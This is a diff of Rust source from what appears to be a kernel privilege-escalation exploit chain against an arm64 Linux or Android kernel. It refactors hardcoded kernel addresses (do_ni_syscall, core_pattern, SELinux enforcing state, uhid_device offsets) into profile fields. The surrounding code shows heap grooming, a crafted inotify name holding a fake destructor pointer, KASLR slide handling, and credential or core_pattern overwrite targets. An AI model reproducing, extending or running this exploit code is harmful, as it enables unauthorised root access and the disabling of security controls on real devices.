@@ -19,22 +19,10 @@ const SANDWICH: usize = 31;
 const GROOM_SOCKS: usize = 100;
 const GROOM_SKBS: usize = 100;
 
-/// Link-time addresses for the g142 6.12.58 build.
-const LINKED_DO_NI_SYSCALL: u64 = 0xffffffc0802562e0;
-const LINKED_CORE_PATTERN_MODE: u64 = 0xffffffc082633dec;
-/// core_pattern char array (kallsyms on g142).
-const LINKED_CORE_PATTERN: u64 = 0xffffffc082633cf8;
-/// struct selinux_state.enforcing (bool @0); the 32-bit word also holds
-/// initialized (1) and the policy capability bytes, so it is never 1.
-/// Address from the g142 kernel profile (syms.txt is a different build and
-/// was wrong for uhid_device_add_worker as well).
-const LINKED_SELINUX_STATE: u64 = 0xffffffc0827e7a60;
-/// uhid_event input_buf offset inside struct uhid_device (BTF type 56704):
-/// devlock 0x00, running 0x30, rd_data 0x38, hid 0x48, input_buf 0x50,
-/// waitq 0x1170 (waitq.head.next therefore 0x1178).
-const UHID_INPUT_BUF_OFF: u64 = 0x050;
-/// input2.size u16 lives at input_buf+4, report data at +6.
-const UHID_INPUT_DATA_OFF: u64 = 0x056;
+/// The fake-sock destructor is read from the mandatory profile key
+/// `do_ni_syscall_link` (resolved from `__arm64_sys_ni_syscall`); it never
+/// participates in address disclosure or privilege. Every kernel address and
+/// offset used by the chain is now a mandatory profile field.
 
 use crate::leak;
 use std::os::unix::fs::OpenOptionsExt;
@@ -1022,7 +1010,7 @@ pub fn chain2(args: &[String]) {
     let mut wtarget: u64 = match wtarg_name.as_str() {
         "" | "cred8" | "cred38" | "cred8e" => 0,
         _ if wtarg_name.starts_with("credchild:") => 0,
-        "corestr" => LINKED_CORE_PATTERN.wrapping_add(slide),
+        "corestr" => crate::profile::get().target_link.wrapping_sub(0xf4).wrapping_add(slide),
         other => u64::from_str_radix(other.trim_start_matches("0x"), 16).unwrap_or(0),
     };
     // The credleak stage stores a fourth field: a 4G-aligned direct-map
@@ -2406,7 +2394,7 @@ fn put32(buf: &mut [u8], off: usize, v: u32) {
 
 /// Build the crafted inotify name (0xcd bytes; object name[] @0x20).
 pub fn build_name(slide: u64, target_link: u64) -> Option<Vec<u8>> {
-    let destr = LINKED_DO_NI_SYSCALL.wrapping_add(slide);
+    let destr = crate::profile::get().do_ni_syscall_link.wrapping_add(slide);
     let target = target_link.wrapping_add(slide);
     if !clean(&destr.to_le_bytes()) {
         return None;
